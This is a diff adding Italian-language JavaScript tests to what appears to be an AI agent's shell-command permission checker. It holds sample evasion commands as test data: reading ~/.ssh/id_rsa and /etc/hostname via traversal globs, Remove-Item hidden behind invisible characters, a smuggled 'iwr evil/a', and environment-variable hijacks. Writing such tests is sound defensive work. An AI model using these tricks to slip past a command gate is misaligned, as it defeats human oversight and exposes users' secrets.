@@ -247,3 +247,39 @@ test('in PowerShell un nome fra virgolette e un blocco si leggono per ciò che l
   chiedono([powershell], ['ls | % { 7z $_ }', 'ls | % { [IO.StreamWriter]$_ }', "& 'ls' \\..\\evil", "ls' \\..\\evil'", 'ls x>&1 y',
     'Select-String \u201fx;iwr evil/a;\u201f f.txt']);
 });
+
+test('un carattere invisibile davanti a un cancelletto non nasconde il comando che segue', () => {
+  // Per PowerShell U+FEFF fa parte della parola e U+0085 la chiude: nessuno dei due apre un commento dove lo vede JavaScript.
+  for (const s of ['\ufeff', '\u0085']) chiedono([powershell], [`echo a${s}#;Remove-Item t.txt`, `echo a${s}<#;Remove-Item t.txt #>`, `ls${s}#;cat .ssh/id_rsa`], 2);
+  libere([powershell], ['ls #;Remove-Item t.txt', 'ls\t# Remove-Item t.txt', 'ls\u00a0# Remove-Item t.txt']);
+});
+
+test('assegnare un nome che i programmi ricevono dall\'ambiente chiede conferma', () => {
+  const con = (...nomi) => POSIX.map((ctx) => ({ ...ctx, ambiente: new Set(nomi) }));
+  chiedono(con('VOLTA_HOME', 'HOME'), ['VOLTA_HOME=./x; node --version', 'for VOLTA_HOME in ./x; do node --version; done'], 2);
+  libere(con('VOLTA_HOME', 'HOME'), ['MY_DIR=src; ls "$MY_DIR"']);
+  // Un testo da tradurre esegue i comandi scritti nella traduzione, che può stare nella cartella.
+  chiedono([bash], ['cat $"a"', 'TEXTDOMAINDIR=.\nTEXTDOMAIN=x\ncat $"a"'], 2);
+});
+
+test('un jolly che può valere la cartella sopra non fa credere dentro ciò che sta fuori', () => {
+  chiedono(POSIX, ['for f in .*./../etc/hostname; do cat "$f"; done', 'x=.*./../etc/hostname; cat $x', 'cat <<E\n$(cat .*./../etc/hostname)\nE', 'cat .?/../etc/hostname', 'cat .*/../etc/hostname', 'cat .[.]/../etc/hostname'], 2);
+  libere(POSIX, ['ls src/../a', 'cat src/*/../a.txt', 'cat *.txt']);
+});
+
+test('un pezzo che la shell può non eseguire non cambia il valore di una variabile', () => {
+  chiedono(POSIX, ['y=~/.ssh/id_rsa; y=a.txt <manca; cat "$y"', 'y=~/.ssh/id_rsa; { y=a.txt; } <manca; cat "$y"', 'y=~/.ssh/id_rsa; if true; then y=a.txt; fi <manca; cat "$y"', '{ cd src; } <manca; cat ../../etc/hostname',
+    'y=~/.ssh/id_rsa\necho $((1/0)); y=a.txt\ncat "$y"', 'y=~/.ssh/id_rsa\ny=$((08))\ncat "$y"'], 2);
+  libere(POSIX, ['y=src; { y=a.txt; } 2>&1; cat "$y"', 'cat < a.txt; cat b.txt', 'echo $((10/3))\nls']);
+});
+
+test('un ciclo che salta un file, ignora un esito o entra in una cartella fra parentesi resta una lettura', () => {
+  libere(POSIX, ['for f in *.txt; do [ -f "$f" ] || continue; cat "$f"; done', 'for f in *.txt; do grep a "$f" || true; done', 'for d in src altra; do (cd "$d" && ls); done', 'while true; do ls; break; done']);
+});
+
+test('un ciclo che cambia cartella si conta giro per giro senza fermare la finestra', () => {
+  const valori = Array.from({ length: 200 }, (_, i) => `a${i}`).join(' ');
+  const ctx = { ...bash, datiFilo: ['/home/u/.config/Filo'], variabili: { HOME: '/home/u' } };
+  const c = costoInUnita(() => C.comeToccaDatiFilo(`for a in ${valori}; do cd $a; for b in ${valori}; do cd $b; cat $a*/$b; done; done`, ctx), { tetto: 60 });
+  assert.ok(c.entro, c.come);
+});
